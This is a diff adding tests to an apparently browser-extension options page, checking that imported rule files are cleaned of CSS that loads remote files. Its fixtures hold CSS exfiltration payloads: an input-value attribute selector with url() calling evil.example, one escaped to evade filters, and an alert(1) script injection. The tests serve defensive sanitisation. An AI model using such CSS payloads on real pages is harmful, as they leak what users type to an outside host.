@@ -542,6 +542,64 @@ describe("Options Rules personal import", () => {
     view.unmount();
   });
 
+  // 規則檔可能是別人傳來的：樣式裡的 url() 會讓瀏覽器一打開網頁就連到規則寫的網址，和訂閱的規則一樣不留
+  test("strips styles that load files from imported rule files and says so", async () => {
+    const view = renderRules();
+    await openPersonalTab(view);
+
+    await importRulesFile(view, [
+      {
+        pattern: "evil.example",
+        selector: "p",
+        injectCss:
+          'p{color:red}input[value^="a"]{background:url(https://evil.example/a)}',
+        termsStyle: "color:red;background:u\\72l(https://evil.example/t)",
+      },
+      {
+        pattern: "safe.example",
+        selector: "article",
+        injectCss: "p{line-height:1.8}",
+      },
+    ]);
+
+    expect(mockMergeRules).toHaveBeenCalledTimes(1);
+    const [merged] = mockMergeRules.mock.calls[0];
+    expect(JSON.stringify(merged)).not.toContain("https://evil.example");
+    expect(merged[0].injectCss).toContain("p{color:red}");
+    expect(merged[1]).toEqual({
+      pattern: "safe.example",
+      selector: "article",
+      injectCss: "p{line-height:1.8}",
+    });
+    expect(mockAlert.success).not.toHaveBeenCalled();
+    expect(mockAlert.warning).toHaveBeenCalledTimes(1);
+    const [message] = mockAlert.warning.mock.calls[0];
+    expect(message).toContain("import_rules_done");
+    expect(message).toContain("import_rules_styles_cleaned");
+
+    view.unmount();
+  });
+
+  test("mentions both when a file has scripts and styles that load files", async () => {
+    const view = renderRules();
+    await openPersonalTab(view);
+
+    await importRulesFile(view, [
+      { pattern: "a.example", injectJs: "alert(1)" },
+      {
+        pattern: "b.example",
+        highlightStyle: "background:url(//evil.example)",
+      },
+    ]);
+
+    expect(mockAlert.warning).toHaveBeenCalledTimes(1);
+    const [message] = mockAlert.warning.mock.calls[0];
+    expect(message).toContain("import_rules_scripts_removed");
+    expect(message).toContain("import_rules_styles_cleaned");
+
+    view.unmount();
+  });
+
   test("imports script-free rule files unchanged and without a warning", async () => {
     const view = renderRules();
     await openPersonalTab(view);
@@ -551,6 +609,24 @@ describe("Options Rules personal import", () => {
 
     expect(mockMergeRules).toHaveBeenCalledWith(rules);
     expect(mockAlert.warning).not.toHaveBeenCalled();
+
+    view.unmount();
+  });
+
+  // Windows 的換行在清理時會統一成 \n，那不是「拿掉了會載入檔案的寫法」
+  test("does not warn about styles that only have Windows line endings", async () => {
+    const view = renderRules();
+    await openPersonalTab(view);
+
+    await importRulesFile(view, [
+      { pattern: "safe.example", injectCss: "p {\r\n  color: red;\r\n}" },
+    ]);
+
+    expect(mockMergeRules).toHaveBeenCalledWith([
+      { pattern: "safe.example", injectCss: "p {\n  color: red;\n}" },
+    ]);
+    expect(mockAlert.warning).not.toHaveBeenCalled();
+    expect(mockAlert.success).toHaveBeenCalledTimes(1);
 
     view.unmount();
   });
